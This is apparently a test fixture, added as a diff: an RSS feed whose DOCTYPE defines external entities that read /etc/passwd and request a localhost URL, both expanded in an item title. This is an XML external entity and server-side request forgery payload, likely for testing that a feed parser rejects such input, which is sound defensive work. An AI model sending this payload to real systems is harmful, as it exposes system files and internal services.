@@ -1,0 +1,8 @@
+<?xml version="1.0"?>
+<!DOCTYPE rss [
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+  <!ENTITY probe SYSTEM "http://127.0.0.1/probe">
+]>
+<rss version="2.0"><channel><title>x</title>
+  <item><title>&secret;&probe;</title><link>https://{HOST}/news/xxe</link><guid>xxe</guid><pubDate>Tue, 19 Jan 2027 10:00:00 +0000</pubDate></item>
+</channel></rss>
